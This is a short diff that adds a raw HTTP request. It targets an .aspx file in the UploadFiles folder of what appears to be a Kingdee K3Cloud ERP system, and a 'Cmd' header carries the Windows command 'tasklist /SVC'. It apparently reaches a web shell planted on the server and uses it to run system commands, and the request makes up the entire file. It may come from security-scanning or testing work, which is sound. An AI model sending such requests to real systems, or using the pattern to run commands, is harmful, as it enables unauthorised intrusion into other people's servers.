@@ -1,0 +1,7 @@
+GET /k3cloud/UploadFiles/kd_e1.aspx HTTP/1.1
+Accept-Encoding: identity
+Host: 127.0.0.1
+User-Agent: Mozilla/5.0
+Cmd: tasklist /SVC
+Connection: close
+
